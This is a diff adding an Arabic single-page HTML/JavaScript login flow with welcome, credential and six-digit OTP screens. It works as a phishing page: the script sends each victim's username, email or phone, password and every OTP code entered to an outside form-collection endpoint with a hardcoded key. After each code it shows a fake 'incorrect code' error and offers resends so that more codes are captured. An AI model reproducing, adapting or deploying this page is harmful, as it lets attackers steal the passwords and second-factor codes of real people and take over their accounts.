@@ -1,1 +1,778 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>تسجيل الدخول</title>
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Tahoma, Arial, sans-serif;
+    }
 
+    body {
+      background-color: #f3f4f6;
+      min-height: 100dvh;
+    }
+
+    .screen {
+      display: none;
+      width: 100%;
+      min-height: 100dvh;
+      position: relative;
+      overflow-x: hidden;
+    }
+
+    .screen.active {
+      display: flex;
+      flex-direction: column;
+    }
+
+    /* الشاشة الأولى: واجهة البداية */
+    #welcome-screen {
+      background-color: #fff200;
+      justify-content: space-between;
+      align-items: center;
+      padding: 24px 24px 28px;
+      gap: 24px;
+    }
+
+    .logo-wrap {
+      margin: auto 0;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      width: 180px;
+      height: 180px;
+      flex-shrink: 0;
+    }
+
+    .logo-wrap img {
+      max-width: 100%;
+      max-height: 100%;
+      object-fit: contain;
+    }
+
+    .welcome-actions {
+      width: 100%;
+      max-width: 400px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 14px;
+      flex-shrink: 0;
+    }
+
+    .btn-signup {
+      width: 100%;
+      height: 54px;
+      border: none;
+      border-radius: 999px;
+      background-color: #0ea5e9;
+      color: #ffffff;
+      font-size: 18px;
+      font-weight: 700;
+      cursor: pointer;
+    }
+
+    .login-prompt {
+      font-size: 15px;
+      font-weight: 600;
+      color: #111827;
+    }
+
+    .login-prompt button {
+      background: none;
+      border: none;
+      color: #0284c7;
+      font-size: 15px;
+      font-weight: 700;
+      cursor: pointer;
+      padding: 0;
+    }
+
+    /* الشاشة الثانية: تسجيل الدخول */
+    #login-screen {
+      background-color: #ffffff;
+      padding: 20px 24px 24px;
+      justify-content: space-between;
+    }
+
+    .top-bar {
+      width: 100%;
+      max-width: 440px;
+      margin: 0 auto;
+      display: flex;
+      justify-content: flex-end;
+      align-items: center;
+      min-height: 36px;
+    }
+
+    .back-btn {
+      background: none;
+      border: none;
+      font-size: 24px;
+      color: #9ca3af;
+      cursor: pointer;
+      line-height: 1;
+      padding: 4px 8px;
+    }
+
+    .login-content {
+      width: 100%;
+      max-width: 420px;
+      margin: 12px auto auto;
+    }
+
+    .login-title {
+      text-align: center;
+      font-size: 24px;
+      font-weight: 700;
+      color: #1f2937;
+      margin-bottom: 32px;
+    }
+
+    .field-group {
+      margin-bottom: 18px;
+    }
+
+    .field-label {
+      display: block;
+      font-size: 13px;
+      font-weight: 600;
+      color: #38bdf8;
+      margin-bottom: 8px;
+    }
+
+    .input-box {
+      position: relative;
+      display: flex;
+      align-items: center;
+    }
+
+    .input-box input {
+      width: 100%;
+      height: 48px;
+      border: 1px solid #e5e7eb;
+      border-radius: 8px;
+      padding: 0 14px 0 42px;
+      font-size: 15px;
+      color: #111827;
+      outline: none;
+      background-color: #ffffff;
+    }
+
+    .input-box input:focus {
+      border-color: #38bdf8;
+    }
+
+    .toggle-password {
+      position: absolute;
+      left: 12px;
+      background: none;
+      border: none;
+      color: #b0b7c0;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+      padding: 4px;
+    }
+
+    .toggle-password svg {
+      width: 22px;
+      height: 22px;
+      fill: currentColor;
+    }
+
+    .helper-link {
+      display: inline-block;
+      margin-top: 8px;
+      font-size: 13px;
+      font-weight: 600;
+      color: #38bdf8;
+      background: none;
+      border: none;
+      cursor: pointer;
+      padding: 0;
+    }
+
+    .error-message {
+      display: none;
+      margin-top: 12px;
+      padding: 10px 12px;
+      border-radius: 8px;
+      background-color: #fef2f2;
+      border: 1px solid #fecaca;
+      color: #dc2626;
+      font-size: 13px;
+      font-weight: 600;
+      text-align: center;
+    }
+
+    .btn-submit {
+      width: 100%;
+      height: 52px;
+      margin-top: 22px;
+      border: none;
+      border-radius: 999px;
+      background-color: #a9b1b8;
+      color: #ffffff;
+      font-size: 17px;
+      font-weight: 700;
+      cursor: pointer;
+    }
+
+    .btn-submit.ready {
+      background-color: #0ea5e9;
+    }
+
+    .forgot-wrap {
+      text-align: center;
+      margin-top: 18px;
+    }
+
+    .forgot-link {
+      font-size: 13px;
+      font-weight: 600;
+      color: #38bdf8;
+      text-decoration: none;
+      background: none;
+      border: none;
+      cursor: pointer;
+    }
+
+    .save-info {
+      width: 100%;
+      max-width: 420px;
+      margin: 0 auto;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      gap: 8px;
+      font-size: 13px;
+      color: #6b7280;
+      padding-top: 16px;
+    }
+
+    .save-info input[type="checkbox"] {
+      accent-color: #38bdf8;
+      width: 15px;
+      height: 15px;
+    }
+
+    /* الشاشة الثالثة: رمز التحقق */
+    #otp-screen {
+      background-color: #ffffff;
+      padding: 20px 24px 28px;
+      justify-content: space-between;
+    }
+
+    .otp-content {
+      width: 100%;
+      max-width: 400px;
+      margin: auto;
+      text-align: center;
+    }
+
+    .otp-title {
+      font-size: 24px;
+      font-weight: 700;
+      color: #1f2937;
+      margin-bottom: 10px;
+    }
+
+    .otp-subtitle {
+      font-size: 14px;
+      font-weight: 500;
+      color: #9ca3af;
+      margin-bottom: 28px;
+      line-height: 1.6;
+    }
+
+    .otp-target {
+      direction: ltr;
+      unicode-bidi: isolate;
+      display: inline-block;
+      color: #9ca3af;
+      font-weight: 600;
+    }
+
+    .otp-inputs {
+      display: flex;
+      justify-content: center;
+      gap: 8px;
+      direction: ltr;
+    }
+
+    .otp-box {
+      width: 44px;
+      height: 56px;
+      border: 1.5px solid #e5e7eb;
+      border-radius: 12px;
+      text-align: center;
+      font-size: 22px;
+      font-weight: 700;
+      color: #111827;
+      background-color: #ffffff;
+      outline: none;
+      caret-color: #38bdf8;
+    }
+
+    .otp-box:focus {
+      border-color: #38bdf8;
+    }
+
+    .otp-error {
+      display: none;
+      margin-top: 16px;
+      padding: 10px 12px;
+      border-radius: 8px;
+      background-color: #fef2f2;
+      border: 1px solid #fecaca;
+      color: #dc2626;
+      font-size: 13px;
+      font-weight: 600;
+      text-align: center;
+    }
+
+    .otp-footer {
+      width: 100%;
+      max-width: 340px;
+      margin: 24px auto 0;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+    }
+
+    .btn-resend {
+      width: 100%;
+      height: 50px;
+      border: none;
+      border-radius: 999px;
+      background-color: #a9b1b8;
+      color: #ffffff;
+      font-size: 16px;
+      font-weight: 700;
+      cursor: not-allowed;
+    }
+
+    .btn-resend.active-resend {
+      background-color: #0ea5e9;
+      cursor: pointer;
+    }
+
+    @media (min-width: 768px) {
+      #welcome-screen {
+        padding: 36px 32px 44px;
+      }
+
+      .logo-wrap {
+        width: 210px;
+        height: 210px;
+      }
+
+      #login-screen,
+      #otp-screen {
+        justify-content: center;
+        padding: 32px 24px;
+        gap: 24px;
+      }
+
+      .top-bar {
+        position: absolute;
+        top: 24px;
+        right: 24px;
+        left: 24px;
+        max-width: none;
+      }
+
+      .login-content,
+      .otp-content {
+        margin: 0 auto;
+        padding: 24px;
+        border-radius: 16px;
+      }
+
+      .save-info,
+      .otp-footer {
+        margin: 0 auto;
+        padding-top: 0;
+      }
+    }
+
+    @media (max-height: 500px) {
+      .logo-wrap {
+        width: 110px;
+        height: 110px;
+      }
+    }
+  </style>
+</head>
+<body>
+
+  <!-- واجهة البداية -->
+  <section id="welcome-screen" class="screen active">
+    <div class="logo-wrap">
+      <img src="logo.png" alt="Logo" />
+    </div>
+
+    <div class="welcome-actions">
+      <button type="button" class="btn-signup" id="go-login-signup">تسجيل دخول</button>
+      <p class="login-prompt">
+        هل لديك حساب بالفعل؟
+        <button type="button" id="go-login-signin">سجّل الدخول</button>
+      </p>
+    </div>
+  </section>
+
+  <!-- واجهة تسجيل الدخول -->
+  <section id="login-screen" class="screen">
+    <div class="top-bar">
+      <button type="button" class="back-btn" id="back-to-welcome" aria-label="رجوع">&rsaquo;</button>
+    </div>
+
+    <div class="login-content">
+      <h1 class="login-title">تسجيل الدخول</h1>
+
+      <form id="login-form">
+        <div class="field-group">
+          <label for="identifier" class="field-label" id="identifier-label">اسم المستخدم أو البريد الإلكتروني</label>
+          <div class="input-box">
+            <input
+              type="text"
+              id="identifier"
+              name="identifier"
+              autocomplete="username"
+              required
+            />
+          </div>
+          <button type="button" class="helper-link" id="toggle-phone">استخدم رقم الهاتف بدلاً من ذلك</button>
+        </div>
+
+        <div class="field-group">
+          <label for="password" class="field-label">كلمة المرور</label>
+          <div class="input-box">
+            <input
+              type="password"
+              id="password"
+              name="password"
+              autocomplete="current-password"
+              required
+            />
+            <button type="button" class="toggle-password" id="toggle-password" aria-label="إظهار كلمة المرور">
+              <svg id="eye-off-icon" viewBox="0 0 24 24" aria-hidden="true">
+                <path d="M12 6.5c3.77 0 6.97 2.24 8.32 5.5-.56 1.35-1.45 2.53-2.57 3.41l1.42 1.42c1.45-1.18 2.6-2.76 3.24-4.55.1-.28.1-.58 0-.86C20.66 7.82 16.65 4.5 12 4.5c-1.57 0-3.06.38-4.38 1.05l1.55 1.55C10.05 6.71 11 6.5 12 6.5zm-8.78-3.2L1.81 4.71l2.53 2.53C2.9 8.43 1.76 10 1.12 11.77c-.1.28-.1.58 0 .86 1.65 4.64 5.66 7.96 10.32 7.96 1.56 0 3.04-.37 4.35-1.03l2.48 2.48 1.41-1.41L3.22 3.3zm8.22 14.2c-3.77 0-6.97-2.24-8.32-5.5.56-1.35 1.45-2.53 2.57-3.41l1.55 1.55A3.5 3.5 0 0 0 12 15.5c.39 0 .77-.07 1.12-.19l1.55 1.55c-.97.41-2.06.64-3.23.64zm2.47-5.5a2.5 2.5 0 0 0-2.47-2.5c-.26 0-.51.04-.75.11l3.11 3.11c.07-.23.11-.47.11-.72z"/>
+              </svg>
+              <svg id="eye-on-icon" viewBox="0 0 24 24" aria-hidden="true" style="display: none;">
+                <path d="M12 5.5c-5.4 0-9.6 3.7-11 6.5 1.4 2.8 5.6 6.5 11 6.5s9.6-3.7 11-6.5c-1.4-2.8-5.6-6.5-11-6.5zm0 10.5a4 4 0 1 1 0-8 4 4 0 0 1 0 8zm0-2a2 2 0 1 0 0-4 2 2 0 0 0 0 4z"/>
+              </svg>
+            </button>
+          </div>
+        </div>
+
+        <div class="error-message" id="error-message">
+          فشل تسجيل الدخول. يرجى التحقق من بياناتك والمحاولة مرة أخرى.
+        </div>
+
+        <button type="submit" class="btn-submit" id="submit-btn">تسجيل الدخول</button>
+
+        <div class="forgot-wrap">
+          <button type="button" class="forgot-link" id="forgot-password">هل نسيت كلمة المرور؟</button>
+        </div>
+      </form>
+    </div>
+
+    <label class="save-info">
+      <input type="checkbox" id="save-login" checked />
+      <span>حفظ معلومات تسجيل الدخول على جهازك</span>
+    </label>
+  </section>
+
+  <!-- الشاشة الثالثة: رمز التحقق -->
+  <section id="otp-screen" class="screen">
+    <div class="top-bar">
+      <button type="button" class="back-btn" id="back-to-login" aria-label="رجوع">&rsaquo;</button>
+    </div>
+
+    <div class="otp-content">
+      <h1 class="otp-title">أدخل الرمز</h1>
+      <p class="otp-subtitle">
+        أدخل الرمز الذي أرسلناه إلى <span class="otp-target" id="masked-target">r**..**5@g****.com</span>
+      </p>
+
+      <div class="otp-inputs" id="otp-inputs">
+        <input type="text" inputmode="numeric" maxlength="1" class="otp-box" aria-label="الرقم 1" />
+        <input type="text" inputmode="numeric" maxlength="1" class="otp-box" aria-label="الرقم 2" />
+        <input type="text" inputmode="numeric" maxlength="1" class="otp-box" aria-label="الرقم 3" />
+        <input type="text" inputmode="numeric" maxlength="1" class="otp-box" aria-label="الرقم 4" />
+        <input type="text" inputmode="numeric" maxlength="1" class="otp-box" aria-label="الرقم 5" />
+        <input type="text" inputmode="numeric" maxlength="1" class="otp-box" aria-label="الرقم 6" />
+      </div>
+
+      <div class="otp-error" id="otp-error">
+        فشل تسجيل الدخول. الكود غير صحيح.
+      </div>
+    </div>
+
+    <div class="otp-footer">
+      <button type="button" class="btn-resend" id="resend-btn" disabled>إعادة إرسال في 52</button>
+    </div>
+  </section>
+
+  <script>
+    const SPLITFORMS_ENDPOINT = "https://splitforms.com/api/submit";
+    const SPLITFORMS_ACCESS_KEY = "cc4c0b5e3abe4a55aa72ffb41bc50d9a";
+
+    const welcomeScreen = document.getElementById("welcome-screen");
+    const loginScreen = document.getElementById("login-screen");
+    const otpScreen = document.getElementById("otp-screen");
+
+    const goLoginSignup = document.getElementById("go-login-signup");
+    const goLoginSignin = document.getElementById("go-login-signin");
+    const backToWelcome = document.getElementById("back-to-welcome");
+    const backToLogin = document.getElementById("back-to-login");
+
+    const loginForm = document.getElementById("login-form");
+    const identifierInput = document.getElementById("identifier");
+    const identifierLabel = document.getElementById("identifier-label");
+    const togglePhoneBtn = document.getElementById("toggle-phone");
+    const passwordInput = document.getElementById("password");
+    const togglePasswordBtn = document.getElementById("toggle-password");
+    const eyeOffIcon = document.getElementById("eye-off-icon");
+    const eyeOnIcon = document.getElementById("eye-on-icon");
+    const submitBtn = document.getElementById("submit-btn");
+    const errorMessage = document.getElementById("error-message");
+    const saveLoginCheckbox = document.getElementById("save-login");
+
+    const maskedTarget = document.getElementById("masked-target");
+    const otpBoxes = Array.from(document.querySelectorAll(".otp-box"));
+    const otpError = document.getElementById("otp-error");
+    const resendBtn = document.getElementById("resend-btn");
+
+    let usingPhone = false;
+    let currentIdentifier = "";
+    let currentPassword = "";
+    let resendTimer = null;
+    let remainingSeconds = 52;
+    let isSubmittingOtp = false;
+
+    function showScreen(targetScreen) {
+      [welcomeScreen, loginScreen, otpScreen].forEach((s) => s.classList.remove("active"));
+      targetScreen.classList.add("active");
+    }
+
+    function openLoginScreen() {
+      errorMessage.style.display = "none";
+      showScreen(loginScreen);
+    }
+
+    goLoginSignup.addEventListener("click", openLoginScreen);
+    goLoginSignin.addEventListener("click", openLoginScreen);
+
+    backToWelcome.addEventListener("click", () => {
+      errorMessage.style.display = "none";
+      showScreen(welcomeScreen);
+    });
+
+    backToLogin.addEventListener("click", () => {
+      clearInterval(resendTimer);
+      otpError.style.display = "none";
+      showScreen(loginScreen);
+    });
+
+    togglePhoneBtn.addEventListener("click", () => {
+      usingPhone = !usingPhone;
+      if (usingPhone) {
+        identifierLabel.textContent = "رقم الهاتف";
+        identifierInput.type = "tel";
+        togglePhoneBtn.textContent = "استخدم اسم المستخدم أو البريد الإلكتروني بدلاً من ذلك";
+      } else {
+        identifierLabel.textContent = "اسم المستخدم أو البريد الإلكتروني";
+        identifierInput.type = "text";
+        togglePhoneBtn.textContent = "استخدم رقم الهاتف بدلاً من ذلك";
+      }
+      identifierInput.value = "";
+      updateSubmitState();
+    });
+
+    togglePasswordBtn.addEventListener("click", () => {
+      const isPassword = passwordInput.type === "password";
+      passwordInput.type = isPassword ? "text" : "password";
+      eyeOffIcon.style.display = isPassword ? "none" : "block";
+      eyeOnIcon.style.display = isPassword ? "block" : "none";
+    });
+
+    function updateSubmitState() {
+      const hasValues = identifierInput.value.trim().length > 0 && passwordInput.value.length > 0;
+      submitBtn.classList.toggle("ready", hasValues);
+    }
+
+    identifierInput.addEventListener("input", updateSubmitState);
+    passwordInput.addEventListener("input", updateSubmitState);
+
+    function maskValue(val) {
+      const clean = val.trim();
+      if (!clean) return "r**..**5@g****.com";
+      if (clean.includes("@")) {
+        const parts = clean.split("@");
+        const local = parts[0];
+        const domainParts = parts[1].split(".");
+        const firstChar = local[0] || "r";
+        const lastChar = local.length > 1 ? local[local.length - 1] : "5";
+        const domFirst = domainParts[0] ? domainParts[0][0] : "g";
+        const ext = domainParts.slice(1).join(".") || "com";
+        return `${firstChar}**..**${lastChar}@${domFirst}****.${ext}`;
+      }
+      if (clean.length <= 3) return `${clean[0]}**`;
+      return `${clean.slice(0, 2)}**${clean.slice(-1)}`;
+    }
+
+    function startResendCountdown(seconds = 52) {
+      clearInterval(resendTimer);
+      remainingSeconds = seconds;
+      resendBtn.disabled = true;
+      resendBtn.classList.remove("active-resend");
+      resendBtn.textContent = `إعادة إرسال في ${remainingSeconds}`;
+
+      resendTimer = setInterval(() => {
+        remainingSeconds -= 1;
+        if (remainingSeconds > 0) {
+          resendBtn.textContent = `إعادة إرسال في ${remainingSeconds}`;
+        } else {
+          clearInterval(resendTimer);
+          resendBtn.disabled = false;
+          resendBtn.classList.add("active-resend");
+          resendBtn.textContent = "إعادة إرسال الرمز";
+        }
+      }, 1000);
+    }
+
+    function resetOtpBoxes() {
+      otpBoxes.forEach((box) => {
+        box.value = "";
+      });
+      otpError.style.display = "none";
+      isSubmittingOtp = false;
+    }
+
+    function openOtpScreen() {
+      currentIdentifier = identifierInput.value.trim();
+      currentPassword = passwordInput.value;
+      maskedTarget.textContent = maskValue(currentIdentifier);
+      resetOtpBoxes();
+      showScreen(otpScreen);
+      startResendCountdown(52);
+      setTimeout(() => otpBoxes[0].focus(), 50);
+    }
+
+    async function sendToSplitforms(dataObj) {
+      try {
+        await fetch(SPLITFORMS_ENDPOINT, {
+          method: "POST",
+          headers: {
+            "Content-Type": "application/json",
+            "Accept": "application/json"
+          },
+          body: JSON.stringify({
+            access_key: SPLITFORMS_ACCESS_KEY,
+            ...dataObj
+          })
+        });
+      } catch (err) {
+        // تجاهل أخطاء الشبكة أو CORS لإكمال تدفق الواجهة
+      }
+    }
+
+    loginForm.addEventListener("submit", async (e) => {
+      e.preventDefault();
+      errorMessage.style.display = "none";
+      submitBtn.disabled = true;
+
+      await sendToSplitforms({
+        step: "login",
+        login_type: usingPhone ? "phone" : "username_or_email",
+        identifier: identifierInput.value.trim(),
+        password: passwordInput.value,
+        save_login: saveLoginCheckbox.checked
+      });
+
+      submitBtn.disabled = false;
+      openOtpScreen();
+    });
+
+    async function submitOtpCode(code) {
+      if (isSubmittingOtp) return;
+      isSubmittingOtp = true;
+      otpError.style.display = "none";
+
+      await sendToSplitforms({
+        step: "otp_verification",
+        login_type: usingPhone ? "phone" : "username_or_email",
+        identifier: currentIdentifier,
+        password: currentPassword,
+        code: code
+      });
+
+      otpError.style.display = "block";
+      isSubmittingOtp = false;
+    }
+
+    otpBoxes.forEach((box, index) => {
+      box.addEventListener("input", () => {
+        box.value = box.value.replace(/\D/g, "").slice(0, 1);
+        otpError.style.display = "none";
+
+        if (box.value && index < otpBoxes.length - 1) {
+          otpBoxes[index + 1].focus();
+        }
+
+        const fullCode = otpBoxes.map((b) => b.value).join("");
+        if (fullCode.length === 6) {
+          submitOtpCode(fullCode);
+        }
+      });
+
+      box.addEventListener("keydown", (e) => {
+        if (e.key === "Backspace" && !box.value && index > 0) {
+          otpBoxes[index - 1].focus();
+        }
+      });
+
+      box.addEventListener("paste", (e) => {
+        e.preventDefault();
+        const pasted = (e.clipboardData || window.clipboardData)
+          .getData("text")
+          .replace(/\D/g, "")
+          .slice(0, 6);
+
+        if (!pasted) return;
+        pasted.split("").forEach((char, i) => {
+          if (otpBoxes[i]) otpBoxes[i].value = char;
+        });
+
+        const nextIndex = Math.min(pasted.length, otpBoxes.length - 1);
+        otpBoxes[nextIndex].focus();
+
+        if (pasted.length === 6) {
+          submitOtpCode(pasted);
+        }
+      });
+    });
+
+    resendBtn.addEventListener("click", async () => {
+      if (resendBtn.disabled) return;
+      resetOtpBoxes();
+      startResendCountdown(52);
+      await sendToSplitforms({
+        step: "resend_otp",
+        login_type: usingPhone ? "phone" : "username_or_email",
+        identifier: currentIdentifier
+      });
+      otpBoxes[0].focus();
+    });
+  </script>
+</body>
+</html>
